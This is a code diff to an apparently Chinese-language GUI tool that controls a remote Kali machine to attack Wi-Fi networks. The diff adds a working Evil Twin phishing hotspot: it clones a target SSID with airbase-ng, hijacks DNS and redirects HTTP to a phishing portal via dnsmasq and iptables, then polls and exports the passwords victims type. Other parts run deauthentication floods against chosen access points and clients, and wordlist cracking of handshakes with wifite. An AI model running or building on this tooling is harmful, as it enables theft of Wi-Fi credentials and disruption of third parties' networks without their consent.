@@ -30,8 +30,15 @@ task_state = {
     "wifite":  {"running": False, "done": False, "ok": False, "message": "", "progress": "", "log": ""},
     "deauth":  {"running": False, "done": False, "ok": False, "message": "", "progress": "", "log": ""},
     "handshake": {"running": False, "done": False, "ok": False, "message": "", "progress": "", "log": ""},
+    "evil":    {"running": False, "done": False, "ok": False, "message": "", "progress": "", "log": ""},
+    "grab":    {"running": False, "done": False, "ok": False, "message": "", "progress": "", "log": ""},
 }
-stop_flags = {"scan": False, "wifite": False, "deauth": False, "handshake": False}
+stop_flags = {"scan": False, "wifite": False, "deauth": False, "handshake": False, "evil": False, "grab": False}
+
+# 日志队列（线程安全）
+import threading as _threading
+_log_lock = _threading.Lock()
+_log_buffer = []  # list of "HH:MM:SS text"
 
 # 任务互斥锁：同一时刻只能跑一个任务
 active_task = {"name": "", "since": 0}
@@ -144,13 +151,18 @@ class Api:
             ssid = (n.get('ssid') or '').replace('"', '&quot;').replace("'", "\\'")
             bssid = (n.get('bssid') or '').replace('"', '&quot;')
             ch = n.get('channel', '')
+            clients = n.get('clients', '0')
+            # 客户端数 >0 时高亮绿色
+            client_style = 'color:var(--green);font-weight:600' if str(clients) != '0' else 'color:var(--text-3)'
             rows += (
                 f"<tr style='cursor:pointer' onclick='pickTarget(\"{ssid}\",\"{bssid}\",\"{ch}\")'>"
+                f"<td onclick='event.stopPropagation()'><input type='checkbox' class='row-check' value='{bssid}'></td>"
                 f"<td>{n.get('ssid','')}</td>"
                 f"<td>{n.get('band','')}</td>"
                 f"<td>{ch}</td>"
                 f"<td>{n.get('signal','')}</td>"
-                f"<td>{n.get('security','')}</td></tr>"
+                f"<td>{n.get('security','')}</td>"
+                f"<td style='{client_style}'>{clients}</td></tr>"
             )
         return rows
 
@@ -203,72 +215,106 @@ class Api:
 
                 # 步骤2：airodump-ng 后台跑，主线程每 3 秒读 CSV 实时更新
                 import time as _time
-                duration_map = {"quick": 25, "standard": 45, "deep": 30, "active": 25}
+                duration_map = {"quick": 40, "standard": 60, "deep": 30, "active": 30}
                 band_map = {"quick": "abg", "standard": "abg", "deep": "bg", "active": "abg"}
-                duration = duration_map.get(mode, 25)
-                band = band_map.get(mode, "abg")
+                # deep 模式：分两轮，先 bg（2.4G）再 a（5G）
+                band_list = ["bg", "a"] if mode == "deep" else [band_map.get(mode, "abg")]
+                total_rounds = len(band_list)
 
-                prefix = f"{core.WORK_DIR}/scan"
-                # 彻底清理：杀所有残留 airodump-ng，等 2 秒确保端口释放
-                core.execute_remote("pkill -9 -f airodump-ng 2>/dev/null; sleep 1", True, timeout=15)
-                core.execute_remote(f"rm -f {prefix}-*.csv {prefix}-*.cap", True, timeout=20)
-                core.wifi_networks = []  # 清空，准备流式填充
+                for round_idx, band in enumerate(band_list):
+                    round_name = f"第{round_idx+1}/{total_rounds}轮" if total_rounds > 1 else ""
+                    band_label = "2.4G" if band == "bg" else ("5G" if band == "a" else "全频段")
+                    duration = duration_map.get(mode, 25)
 
-                # 后台启动 airodump-ng（sudo 下 $! 取不到 PID，用 pgrep 找）
-                cmd = (f"cd {core.WORK_DIR} && timeout -s INT {duration} "
-                       f"airodump-ng --band {band} --write-interval 5 --output-format csv "
-                       f"-w scan {mon}")
-                log_file = f"{core.WORK_DIR}/logs/scan_airodump.log"
-                wrapped = f"nohup bash -c \"{cmd}\" > {log_file} 2>&1 &"
-                core.execute_remote(wrapped, True, timeout=15)
-                # 等 3 秒让 airodump-ng 启动并第一次写 CSV
-                __import__('time').sleep(3)
+                    set_state("scan", progress=f"{mode_name}：{round_name} 扫描 {band_label} ({duration}s)...")
 
-                # 验证 airodump-ng 是否真的在跑
-                _, ps_check, _ = core.execute_remote("pgrep -f airodump-ng | head -1", timeout=5)
-                if not ps_check.strip():
-                    # airodump-ng 没启动成功，读日志报错
-                    _, err_log, _ = core.execute_remote(f"cat {log_file} 2>&1", timeout=5)
-                    set_state("scan", running=False, done=True, ok=False,
-                              message=f"airodump-ng 启动失败。\n\n--- 日志 ---\n{err_log or '(空)'}",
-                              progress="启动失败")
-                    return
+                    prefix = f"{core.WORK_DIR}/scan"
+                    # 彻底清理：杀所有残留 airodump-ng，等 2 秒确保端口释放
+                    core.execute_remote("pkill -9 -f airodump-ng 2>/dev/null; sleep 1", True, timeout=15)
+                    core.execute_remote(f"rm -f {prefix}-*.csv {prefix}-*.cap", True, timeout=20)
+                    # 不清空 core.wifi_networks，累计合并（去重由 BSSID 判断）
 
-                # 主线程每 3 秒读一次 CSV，实时更新 wifi_networks
-                # 不依赖 PID 检查，跑够 duration 秒就停
-                start_time = _time.time()
-                while True:
+                    # 后台启动 airodump-ng（sudo 下 $! 取不到 PID，用 pgrep 找）
+                    cmd = (f"cd {core.WORK_DIR} && timeout -s INT {duration} "
+                           f"airodump-ng --band {band} --write-interval 5 --output-format csv "
+                           f"-w scan {mon}")
+                    log_file = f"{core.WORK_DIR}/logs/scan_airodump.log"
+                    wrapped = f"nohup bash -c \"{cmd}\" > {log_file} 2>&1 &"
+                    core.execute_remote(wrapped, True, timeout=15)
+                    # 等 3 秒让 airodump-ng 启动并第一次写 CSV
+                    __import__('time').sleep(3)
+
+                    # 验证 airodump-ng 是否真的在跑
+                    _, ps_check, _ = core.execute_remote("pgrep -f airodump-ng | head -1", timeout=5)
+                    if not ps_check.strip():
+                        # airodump-ng 没启动成功，读日志报错
+                        _, err_log, _ = core.execute_remote(f"cat {log_file} 2>&1", timeout=5)
+                        set_state("scan", running=False, done=True, ok=False,
+                                  message=f"airodump-ng 启动失败。\n\n--- 日志 ---\n{err_log or '(空)'}",
+                                  progress="启动失败")
+                        return
+
+                    # 主线程每 3 秒读一次 CSV，实时更新 wifi_networks
+                    start_time = _time.time()
+                    while True:
+                        if stop_flags.get("scan"):
+                            break
+                        elapsed = int(_time.time() - start_time)
+                        if elapsed >= duration:
+                            break
+                        # 读所有 CSV 文件
+                        _, all_csv, _ = core.execute_remote(f"cat {prefix}-*.csv 2>/dev/null", timeout=10)
+                        if all_csv:
+                            fresh = core.parse_airodump_csv(all_csv)
+                            if fresh:
+                                # 先给每个网络算 clients
+                                for item in fresh:
+                                    item["clients"] = str(core.count_clients(all_csv, item["bssid"]))
+                                # 按 BSSID 建索引，更新已有的或追加新的
+                                existing = {n["bssid"]: n for n in core.wifi_networks}
+                                for item in fresh:
+                                    if item["bssid"] in existing:
+                                        # 更新 clients 和 signal（有新数据就刷新）
+                                        existing[item["bssid"]]["clients"] = item["clients"]
+                                        existing[item["bssid"]]["signal"] = item["signal"]
+                                    else:
+                                        core.wifi_networks.append(item)
+                                        existing[item["bssid"]] = item
+                            # 调试：如果 CSV 里有 Station 数据，推到日志窗口
+                            if "Station MAC" in all_csv:
+                                station_lines = [l for l in all_csv.splitlines() if l.strip() and not l.startswith("BSSID") and not l.startswith("Station MAC") and "," in l]
+                                # 只在有客户端数据时推一次
+                                if elapsed % 9 == 0:  # 每 9 秒推一次
+                                    try:
+                                        log_window.evaluate_js(f"appendLog({__import__('json').dumps('[扫描] Station 数据: ' + str(len([l for l in station_lines if not l.startswith('BSSID')])) + ' 行')})")
+                                    except Exception:
+                                        pass
+                        count = len(core.wifi_networks)
+                        set_state("scan", progress=f"{mode_name}：{round_name} {band_label} 已发现 {count} 个... ({elapsed}s/{duration}s)")
+                        _time.sleep(3)
+
+                    # 停止 airodump-ng
+                    core.execute_remote("pkill -f airodump-ng", True, timeout=10)
+
+                    # 最终补读一次 CSV 看有没有新数据
+                    _, all_csv, _ = core.execute_remote(f"cat {prefix}-*.csv 2>/dev/null", timeout=15)
+                    fresh = core.parse_airodump_csv(all_csv or "")
+                    if fresh:
+                        for item in fresh:
+                            item["clients"] = str(core.count_clients(all_csv or "", item["bssid"]))
+                        existing = {n["bssid"]: n for n in core.wifi_networks}
+                        for item in fresh:
+                            if item["bssid"] in existing:
+                                existing[item["bssid"]]["clients"] = item["clients"]
+                                existing[item["bssid"]]["signal"] = item["signal"]
+                            else:
+                                core.wifi_networks.append(item)
+
+                    # 如果用户点了停止，跳出轮次循环
                     if stop_flags.get("scan"):
                         break
-                    elapsed = int(_time.time() - start_time)
-                    if elapsed >= duration:
-                        break
-                    # 读所有 CSV 文件
-                    _, all_csv, _ = core.execute_remote(f"cat {prefix}-*.csv 2>/dev/null", timeout=10)
-                    if all_csv:
-                        fresh = core.parse_airodump_csv(all_csv)
-                        for item in fresh:
-                            item["clients"] = str(core.count_clients(all_csv, item["bssid"]))
-                        core.wifi_networks = core.merge_scan_results(fresh) if fresh else []
-                    count = len(core.wifi_networks)
-                    set_state("scan", progress=f"{mode_name}：已发现 {count} 个网络... ({elapsed}s/{duration}s)")
-                    _time.sleep(3)
 
-                # 停止 airodump-ng
-                core.execute_remote("pkill -f airodump-ng", True, timeout=10)
-
-                # 最终直接用流式积累的 core.wifi_networks（不重新读 CSV，避免被 kill 截断）
-                # 再尝试补读一次 CSV 看有没有新数据
-                _, all_csv, _ = core.execute_remote(f"cat {prefix}-*.csv 2>/dev/null", timeout=15)
-                fresh = core.parse_airodump_csv(all_csv or "")
-                if fresh:
-                    for item in fresh:
-                        item["clients"] = str(core.count_clients(all_csv or "", item["bssid"]))
-                    # 合并到已有的，而不是覆盖
-                    existing_bssids = {n["bssid"] for n in core.wifi_networks}
-                    for item in fresh:
-                        if item["bssid"] not in existing_bssids:
-                            core.wifi_networks.append(item)
+                # 所有轮次完成（不再自动补抓，改成用户手动点按钮）
                 nets = list(core.wifi_networks)
 
                 # 步骤2.5：诊断 - 如果扫到 0 个
@@ -277,8 +323,7 @@ class Api:
                         _, ls_out, _ = core.execute_remote(f"ls -la {core.WORK_DIR}/scan-* 2>&1", timeout=10)
                         _, head_csv, _ = core.execute_remote(f"head -30 {core.WORK_DIR}/scan-01.csv 2>&1", timeout=10)
                         diag = "=== 诊断信息 ===\n"
-                        diag += f"网卡: {mon}  频段: {band}  时长: {duration}s\n"
-                        diag += f"--- airodump stdout 尾部 ---\n{(out or '')[-400:]}\n\n"
+                        diag += f"网卡: {mon}  频段: {band_list}  时长: {duration}s/轮\n"
                         diag += f"--- CSV 文件列表 ---\n{ls_out or '(空)'}\n\n"
                         diag += f"--- scan-01.csv 前30行 ---\n{head_csv or '(空)'}\n"
                         set_state("scan", running=False, done=True, ok=False,
@@ -345,8 +390,8 @@ class Api:
 
                 set_state("deauth", progress=f"信道 {channel} 已锁定，启动 aireplay-ng...")
 
-                # 构造 aireplay-ng 命令（用有限次数，避免 timeout 杀进程丢输出）
-                args = f"-0 5 -D -a {bssid}"
+                # 构造 aireplay-ng 命令（每次发 1 个帧，每秒刷新）
+                args = f"-0 1 -D -a {bssid}"
                 if client_mac:
                     args += f" -c {client_mac}"
 
@@ -490,14 +535,289 @@ class Api:
     def get_handshake_state(self):
         return get_state("handshake")
 
+    # ---- EvilTwin 钓鱼热点 ----
+    def start_evil_twin(self, ssid, bssid, channel):
+        if task_state["evil"]["running"]:
+            return "already"
+        if not core.ssh_connected:
+            return "not_connected"
+        occupied = _try_acquire("evil")
+        if occupied:
+            return f"busy:{occupied}"
+        stop_flags["evil"] = False
+        set_state("evil", running=True, done=False, ok=False,
+                  message="", progress=f"搭建假热点 {ssid}...")
+
+        def worker():
+            try:
+                if not core.ensure_adapter_and_monitor():
+                    set_state("evil", running=False, done=True, ok=False,
+                              message="监听网卡未就绪", progress="失败")
+                    return
+                mon = core.monitor_interface
+                evil_dir = f"{core.WORK_DIR}/evil"
+
+                def _log(text):
+                    """同时更新 state 和推到日志窗口"""
+                    set_state("evil", progress=text)
+                    try:
+                        log_window.evaluate_js(f"appendLog({__import__('json').dumps(text)})")
+                    except Exception:
+                        pass
+
+                def _log_raw(tag, text):
+                    """推详细原始输出到日志窗口"""
+                    try:
+                        log_window.evaluate_js(f"appendLog({__import__('json').dumps('['+tag+'] '+text)})")
+                    except Exception:
+                        pass
+
+                _log(f"[1/7] 检查监听网卡: {mon}")
+
+                # 信道锁定
+                core.lock_channel(channel)
+                _log(f"[2/7] 信道 {channel} 已锁定")
+
+                # 清理旧的
+                _log("[3/7] 清理旧进程和旧数据...")
+                core.execute_remote("pkill -9 -f airbase-ng 2>/dev/null; pkill -9 -f dnsmasq 2>/dev/null; pkill -9 -f portal.py 2>/dev/null; sleep 1", True, timeout=15)
+                core.execute_remote(f"rm -f {evil_dir}/creds.txt {evil_dir}/visits.txt", True, timeout=10)
+
+                # 上传 portal.py
+                _log("[4/7] 上传钓鱼页面脚本...")
+                core.execute_remote(
+                    f"mkdir -p {evil_dir} && cat > {evil_dir}/portal.py <<'PYEOF'\n"
+                    + core.PORTAL_SCRIPT +
+                    "\nPYEOF\nchmod 755 " + f"{evil_dir}/portal.py")
+
+                # dnsmasq 配置
+                core.execute_remote(f"cat > {evil_dir}/dnsmasq.conf <<'EOF'\n"
+                    "interface=at0\n"
+                    "bind-interfaces\n"
+                    "except-interface=lo\n"
+                    "dhcp-range=10.0.0.10,10.0.0.100,8h\n"
+                    "dhcp-option=3,10.0.0.1\n"
+                    "dhcp-option=6,10.0.0.1\n"
+                    "address=/#/10.0.0.1\n"
+                    "no-resolv\n"
+                    "log-queries\n"
+                    "log-dhcp\n"
+                    f"EOF\nchmod 644 {evil_dir}/dnsmasq.conf")
+                core.execute_remote("systemctl stop dnsmasq 2>/dev/null; systemctl stop hostapd 2>/dev/null", True, timeout=20)
+
+                # 启动 airbase-ng
+                _log("[5/7] 启动伪造热点 (airbase-ng)...")
+                core.execute_remote(f"nohup airbase-ng -e {core.q(ssid)} -c {channel} -P -v {mon} > {evil_dir}/airbase.log 2>&1 &", True, timeout=15)
+                __import__('time').sleep(5)
+
+                # 检查 airbase 是否活着
+                _, ps, _ = core.execute_remote("pgrep -f airbase-ng | head -1", timeout=5)
+                if not ps.strip():
+                    _, err, _ = core.execute_remote(f"tail -20 {evil_dir}/airbase.log", timeout=5)
+                    _log_raw("airbase 错误", err or "(空)")
+                    set_state("evil", running=False, done=True, ok=False,
+                              message=f"airbase-ng 启动失败：\n{err}", progress="失败")
+                    return
+                _, ab_log, _ = core.execute_remote(f"tail -10 {evil_dir}/airbase.log", timeout=5)
+                _log_raw("airbase", ab_log or "")
+
+                # 配置 at0
+                _log("[6/7] 配置 at0 网卡与 NAT...")
+                core.remote_root(
+                    "ip link set at0 up; sleep 1; ip addr add 10.0.0.1/24 dev at0; "
+                    "sysctl -w net.ipv4.ip_forward=1; "
+                    "iptables -t nat -A PREROUTING -i at0 -p tcp --dport 80 "
+                    "! -d 10.0.0.1 -j DNAT --to-destination 10.0.0.1:80")
+
+                # 启动 dnsmasq
+                _log("[7/7] 启动 DHCP/DNS 劫持 + 钓鱼页面...")
+                core.execute_remote(f"nohup dnsmasq -C {evil_dir}/dnsmasq.conf --no-daemon > {evil_dir}/dnsmasq.log 2>&1 &", True, timeout=10)
+                __import__('time').sleep(2)
+                core.execute_remote(f"nohup python3 {evil_dir}/portal.py > {evil_dir}/portal.log 2>&1 &", True, timeout=10)
+                __import__('time').sleep(2)
+
+                # 自检
+                check = core.remote_root(
+                    "ip -4 addr show at0 2>/dev/null | grep inet || echo MISSING_AT0; "
+                    "ss -tln 2>/dev/null | grep ':80 ' || echo MISSING_HTTP; "
+                    "ss -uln 2>/dev/null | grep ':53 ' || echo MISSING_DNS")
+                _log(f"假热点已上线: {ssid} | 网关 10.0.0.1")
+                _log_raw("自检", check[1] if isinstance(check, tuple) else str(check))
+
+                # 轮询捕获结果 + 详细日志
+                last_ab = 0
+                last_dns = 0
+                last_portal = 0
+                while not stop_flags["evil"]:
+                    __import__('time').sleep(3)
+                    _, creds, _ = core.execute_remote(f"cat {evil_dir}/creds.txt 2>/dev/null", timeout=5)
+                    _, visits, _ = core.execute_remote(f"wc -l < {evil_dir}/visits.txt 2>/dev/null", timeout=5)
+                    cred_lines = [l for l in (creds or "").strip().split("\n") if l.strip()]
+
+                    # 读各组件日志增量
+                    _, ab_new, _ = core.execute_remote(f"tail -c +{last_ab+1} {evil_dir}/airbase.log 2>/dev/null", timeout=5)
+                    if ab_new:
+                        last_ab += len(ab_new.encode('utf-8', errors='ignore'))
+                        _log_raw("airbase", ab_new[-300:])
+                    _, dns_new, _ = core.execute_remote(f"tail -c +{last_dns+1} {evil_dir}/dnsmasq.log 2>/dev/null", timeout=5)
+                    if dns_new:
+                        last_dns += len(dns_new.encode('utf-8', errors='ignore'))
+                        _log_raw("dnsmasq", dns_new[-300:])
+                    _, po_new, _ = core.execute_remote(f"tail -c +{last_portal+1} {evil_dir}/portal.log 2>/dev/null", timeout=5)
+                    if po_new:
+                        last_portal += len(po_new.encode('utf-8', errors='ignore'))
+                        _log_raw("portal", po_new[-300:])
+
+                    set_state("evil",
+                              progress=f"假热点运行中 | 访客 {visits.strip() or '0'} | 捕获 {len(cred_lines)} 条",
+                              log=(creds or "暂无捕获")[-400:])
+
+                # 停止
+                _log("正在停止并清理...")
+                core.execute_remote("pkill -9 -f airbase-ng 2>/dev/null; pkill -9 -f dnsmasq 2>/dev/null; pkill -9 -f portal.py 2>/dev/null", True, timeout=10)
+                core.evil_twin_cleanup()
+
+                _, creds, _ = core.execute_remote(f"cat {evil_dir}/creds.txt 2>/dev/null", timeout=5)
+                cred_lines = [l for l in (creds or "").strip().split("\n") if l.strip()]
+                msg = "=== EvilTwin 已停止 ===\n\n捕获的凭证：\n"
+                msg += "\n".join(cred_lines) if cred_lines else "（暂无捕获）"
+                set_state("evil", running=False, done=True, ok=True,
+                          message=msg, progress="已停止")
+            except Exception as e:
+                set_state("evil", running=False, done=True, ok=False,
+                          message=f"EvilTwin 异常：{e}", progress="出错")
+                try:
+                    core.execute_remote("pkill -9 -f airbase-ng; pkill -9 -f dnsmasq; pkill -9 -f portal.py", True, timeout=10)
+                    core.evil_twin_cleanup()
+                except Exception:
+                    pass
+            finally:
+                _release("evil")
+
+        threading.Thread(target=worker, daemon=True).start()
+        return "started"
+
+    def stop_evil_twin(self):
+        stop_flags["evil"] = True
+        return "stopping"
+
+    def get_evil_twin_state(self):
+        return get_state("evil")
+
     def clear_scan(self):
         try:
             core.gui_clear_scan()
+            # 同时清空 scan state 里的 rows，避免下次 get_scan_state 返回旧数据
+            with state_lock:
+                task_state["scan"]["rows"] = ""
+                task_state["scan"]["message"] = ""
+                task_state["scan"]["progress"] = ""
             return "ok"
         except Exception as e:
             return str(e)
 
-    # ---- wifite2 全自动 ----
+    def grab_clients(self, bssids=None, duration=8):
+        """锁信道补抓客户端。bssids=None 表示全部网络，传列表只补抓指定的。"""
+        if not core.ssh_connected:
+            return "not_connected"
+        if task_state["grab"]["running"]:
+            return "already"
+        occupied = _try_acquire("grab")
+        if occupied:
+            return f"busy:{occupied}"
+
+        stop_flags["grab"] = False
+        set_state("grab", running=True, done=False, ok=False, message="", progress="准备补抓客户端...", log="")
+
+        def worker():
+            try:
+                ok = core.ensure_adapter_and_monitor()
+                if not ok:
+                    set_state("grab", running=False, done=True, ok=False,
+                              message="监听网卡未就绪", progress="失败")
+                    return
+                mon = core.monitor_interface
+
+                # 确定要补抓的网络
+                if bssids and bssids != "all":
+                    targets = [n for n in core.wifi_networks if n["bssid"] in bssids]
+                else:
+                    targets = list(core.wifi_networks)
+
+                if not targets:
+                    set_state("grab", running=False, done=True, ok=False,
+                              message="没有可补抓的网络", progress="无目标")
+                    return
+
+                set_state("grab", progress=f"开始补抓 {len(targets)} 个网络的客户端...")
+
+                for idx, net in enumerate(targets):
+                    if stop_flags["grab"]:
+                        break
+                    ch = net.get("channel", "")
+                    bssid = net.get("bssid", "")
+                    ssid = net.get("ssid", "")
+                    if not ch or not bssid:
+                        continue
+
+                    set_state("grab",
+                              progress=f"[{idx+1}/{len(targets)}] 锁信道 {ch} 抓 {ssid} ({bssid})...",
+                              log=f"正在扫描 {ssid}...")
+
+                    # 锁信道
+                    core.lock_channel(ch)
+                    core.execute_remote("pkill -9 -f airodump-ng 2>/dev/null; sleep 1", True, timeout=10)
+                    core.execute_remote(f"rm -f {core.WORK_DIR}/cli-*.csv", True, timeout=10)
+
+                    # 锁信道跑 8 秒
+                    cli_cmd = (f"cd {core.WORK_DIR} && timeout -s INT {duration} "
+                               f"airodump-ng -c {ch} --bssid {bssid} "
+                               f"--write-interval 3 --output-format csv -w cli {mon}")
+                    core.execute_remote(f"nohup bash -c \"{cli_cmd}\" > {core.WORK_DIR}/logs/cli.log 2>&1 &",
+                                        True, timeout=10)
+                    __import__('time').sleep(duration + 2)
+                    core.execute_remote("pkill -9 -f airodump-ng 2>/dev/null", True, timeout=10)
+
+                    # 读 CSV
+                    _, cli_csv, _ = core.execute_remote(f"cat {core.WORK_DIR}/cli-*.csv 2>/dev/null", timeout=10)
+                    if cli_csv:
+                        new_count = core.count_clients(cli_csv, bssid)
+                        # 更新到列表（取较大值）
+                        for n in core.wifi_networks:
+                            if n["bssid"] == bssid:
+                                old = int(n.get("clients", "0") or 0)
+                                if new_count > old:
+                                    n["clients"] = str(new_count)
+                                    n["clients_updated"] = True
+                                break
+                        set_state("grab",
+                                  progress=f"[{idx+1}/{len(targets)}] {ssid}: {new_count} 个客户端",
+                                  log=f"{ssid} -> {new_count} 个客户端")
+                    else:
+                        set_state("grab",
+                                  progress=f"[{idx+1}/{len(targets)}] {ssid}: 无数据",
+                                  log=f"{ssid}: 未抓到数据")
+
+                # 完成
+                total_clients = sum(int(n.get("clients", "0") or 0) for n in core.wifi_networks)
+                set_state("grab", running=False, done=True, ok=True,
+                          message=f"补抓完成。共 {len(core.wifi_networks)} 个网络，{total_clients} 个客户端",
+                          progress=f"完成，{total_clients} 个客户端")
+            except Exception as e:
+                set_state("grab", running=False, done=True, ok=False,
+                          message=f"补抓异常：{e}", progress="出错")
+            finally:
+                _release("grab")
+
+        threading.Thread(target=worker, daemon=True).start()
+        return "started"
+
+    def stop_grab(self):
+        stop_flags["grab"] = True
+        return "stopping"
+
+    def get_grab_state(self):
+        return get_state("grab")
     def start_wifite(self, minutes=20):
         if task_state["wifite"]["running"]:
             return "already"
@@ -517,21 +837,56 @@ class Api:
                               message="监听网卡未就绪", progress="失败")
                     return
                 set_state("wifite", progress="启动 wifite2 扫描所有网络...")
-                # 后台跑，循环读日志
+                # 后台跑，实时读日志
+                log_file = f"{core.WORK_DIR}/logs/wifite_run.log"
+                core.execute_remote("pkill -9 -f wifite 2>/dev/null; sleep 1", True, timeout=10)
+                core.execute_remote(f"rm -f {log_file}", True, timeout=5)
                 cmd = (f"cd {core.WORK_DIR} && "
                        f"script -qec \"wifite --dict /usr/share/wordlists/rockyou.txt "
-                       f"--kill -mac -p 90\" /dev/null 2>&1")
-                core.execute_remote("pkill -f wifite", True, timeout=10)
-                _, out, err = core.execute_remote(cmd, True, timeout=int(minutes) * 60)
-                # 结束后读已采集的破解结果
+                       f"--kill -mac -p 90\" {log_file} 2>&1 &")
+                core.execute_remote(cmd, True, timeout=15)
+
+                # 轮询日志
+                max_wait = int(minutes) * 60
+                start = __import__('time').time()
+                last_size = 0
+                while not stop_flags["wifite"]:
+                    elapsed = int(__import__('time').time() - start)
+                    if elapsed >= max_wait:
+                        break
+                    __import__('time').sleep(2)
+                    # 读新增日志
+                    _, new_log, _ = core.execute_remote(
+                        f"tail -c +{last_size + 1} {log_file} 2>/dev/null", timeout=5)
+                    if new_log:
+                        last_size += len(new_log.encode('utf-8', errors='ignore'))
+                        # 推到日志窗口
+                        try:
+                            log_window.evaluate_js(f"appendLog({__import__('json').dumps(new_log)})")
+                        except Exception:
+                            pass
+                    # 读破解结果
+                    _, cracked, _ = core.execute_remote(
+                        "cat /root/.wifite/cracked.json 2>/dev/null", timeout=5)
+                    cracked_lines = [l for l in (cracked or "").strip().split("\n") if l.strip()]
+                    set_state("wifite",
+                              progress=f"运行中 {elapsed}s/{max_wait}s ｜ 已破解 {len(cracked_lines)} 个",
+                              log=new_log[-400:] if new_log else "")
+
+                # 停止
+                core.execute_remote("pkill -INT wifite 2>/dev/null", True, timeout=10)
+                __import__('time').sleep(2)
+                core.execute_remote("pkill -9 -f wifite 2>/dev/null", True, timeout=10)
+
+                # 最终读已采集数据
                 _, cracked, _ = core.execute_remote(
                     "cat /root/.wifite/cracked.json 2>/dev/null; "
                     "ls -la /root/.wifite/ 2>/dev/null", timeout=10)
-                tail = (out or "")[-1500:]
+                _, tail, _ = core.execute_remote(f"tail -50 {log_file} 2>/dev/null", timeout=10)
                 msg = "=== wifite2 运行结束 ===\n\n"
                 msg += "--- 已采集数据 ---\n"
                 msg += (cracked or "（暂无破解结果）") + "\n\n--- 运行日志尾部 ---\n"
-                msg += tail
+                msg += (tail or "")[-1500:]
                 set_state("wifite", running=False, done=True, ok=True,
                           message=msg, progress="运行结束")
             except Exception as e:
@@ -558,71 +913,92 @@ class Api:
 
     # ---- 日志窗口控制 ----
     def open_log_window(self, title="实时日志"):
-        """聚焦/显示已预创建的日志窗口"""
-        global log_window
+        """动态创建/显示日志窗口"""
+        global log_window, api
         try:
+            # 如果已有窗口，尝试 show
             if log_window:
-                log_window.show()
-                log_window.raise_()
-            return "ok"
+                try:
+                    log_window.show()
+                    log_window.raise_()
+                    return "ok"
+                except Exception:
+                    log_window = None  # 窗口已销毁，重建
+            # 动态创建新日志窗口
+            log_window = webview.create_window(
+                "实时日志",
+                os.path.join(os.path.dirname(os.path.abspath(__file__)), "gui", "log.html"),
+                js_api=self,  # 用 self 作为 js_api（Api 实例）
+                width=650, height=450,
+                x=300, y=200,
+                min_size=(400, 250),
+                frameless=False,
+            )
+            return "created"
         except Exception as e:
             return f"error:{e}"
 
     def push_log(self, text):
-        """往日志窗口推一行文本"""
+        """往日志队列追加一行"""
         try:
-            if log_window:
-                log_window.evaluate_js(f"appendLog({__import__('json').dumps(text)})")
+            import datetime
+            ts = datetime.datetime.now().strftime("%H:%M:%S")
+            line = f"[{ts}] {text}"
+            with _log_lock:
+                _log_buffer.append(line)
+                if len(_log_buffer) > 2000:
+                    del _log_buffer[:500]
             return "ok"
         except Exception:
             return "ok"
+
+    def get_log_since(self, idx=0):
+        """前端轮询：返回 idx 之后的新日志"""
+        try:
+            with _log_lock:
+                total = len(_log_buffer)
+                new_lines = _log_buffer[idx:] if idx < total else []
+            return {"idx": total, "lines": new_lines}
+        except Exception:
+            return {"idx": 0, "lines": []}
+
+    def clear_log(self):
+        with _log_lock:
+            _log_buffer.clear()
+        return "ok"
 
     def get_active_task(self):
         """返回当前占用的任务名，空表示空闲"""
         return active_task["name"]
 
-    # ---- 导出（原生保存对话框） ----
-    def _save_dialog(self, title, default_name, file_types):
-        """弹原生保存对话框，返回用户选的路径，取消返回 None。"""
-        if not window:
-            return None
-        result = window.create_file_dialog(
-            webview.SAVE_DIALOG,
-            save_filename=default_name,
-            file_types=file_types,
-        )
-        # pywebview 返回 list 或 str
-        if isinstance(result, list):
-            return result[0] if result else None
-        return result
+    # ---- 导出（直接保存到桌面，不弹对话框避免死锁） ----
+    def _get_export_dir(self):
+        """获取桌面导出目录"""
+        import os
+        desktop = os.path.join(os.path.expanduser("~"), "Desktop")
+        if not os.path.isdir(desktop):
+            desktop = os.path.expanduser("~")
+        out_dir = os.path.join(desktop, "ACK_WiFi_Export")
+        os.makedirs(out_dir, exist_ok=True)
+        return out_dir
 
-    def export_scan_csv(self):
-        """导出扫描结果为 CSV。"""
+    def get_scan_csv_data(self):
+        """返回扫描 CSV 内容（前端弹保存对话框）"""
         import csv, io
         nets = core.wifi_networks
         if not nets:
             return "no_data"
-        path = self._save_dialog(
-            "导出扫描结果", "wifi_scan.csv",
-            [("CSV 文件", "*.csv"), ("所有文件", "*.*")])
-        if not path:
-            return "cancelled"
-        try:
-            buf = io.StringIO()
-            w = csv.writer(buf)
-            w.writerow(["SSID", "BSSID", "频段", "信道", "信号", "加密", "客户端数"])
-            for n in nets:
-                w.writerow([n.get("ssid",""), n.get("bssid",""), n.get("band",""),
-                            n.get("channel",""), n.get("signal",""),
-                            n.get("security",""), n.get("clients","0")])
-            with open(path, "w", encoding="utf-8-sig", newline="") as f:
-                f.write(buf.getvalue())
-            return f"ok:{path}:{len(nets)}"
-        except Exception as e:
-            return f"error:{e}"
+        buf = io.StringIO()
+        w = csv.writer(buf)
+        w.writerow(["SSID", "BSSID", "频段", "信道", "信号", "加密", "客户端数"])
+        for n in nets:
+            w.writerow([n.get("ssid",""), n.get("bssid",""), n.get("band",""),
+                        n.get("channel",""), n.get("signal",""),
+                        n.get("security",""), n.get("clients","0")])
+        return buf.getvalue()
 
-    def export_capture_csv(self):
-        """导出 Evil Twin 捕获凭证为 CSV（从 Kali 拉取）。"""
+    def get_capture_csv_data(self):
+        """返回捕获凭证 CSV 内容"""
         import csv, io
         if not core.ssh_connected:
             return "not_connected"
@@ -634,43 +1010,22 @@ class Api:
                 rows.append(parts)
         if not rows:
             return "no_data"
-        path = self._save_dialog(
-            "导出捕获凭证", "evil_twin_creds.csv",
-            [("CSV 文件", "*.csv"), ("所有文件", "*.*")])
-        if not path:
-            return "cancelled"
-        try:
-            buf = io.StringIO()
-            w = csv.writer(buf)
-            w.writerow(["时间", "客户端IP", "密码"])
-            for r in rows:
-                w.writerow(r)
-            with open(path, "w", encoding="utf-8-sig", newline="") as f:
-                f.write(buf.getvalue())
-            return f"ok:{path}:{len(rows)}"
-        except Exception as e:
-            return f"error:{e}"
+        buf = io.StringIO()
+        w = csv.writer(buf)
+        w.writerow(["时间", "客户端IP", "密码"])
+        for r in rows:
+            w.writerow(r)
+        return buf.getvalue()
 
-    def export_wifite_json(self):
-        """导出 wifite 破解结果为结构化 JSON。"""
-        import json
+    def get_wifite_json_data(self):
+        """返回 wifite 破解 JSON 内容"""
         if not core.ssh_connected:
             return "not_connected"
         _, text, _ = core.execute_remote(
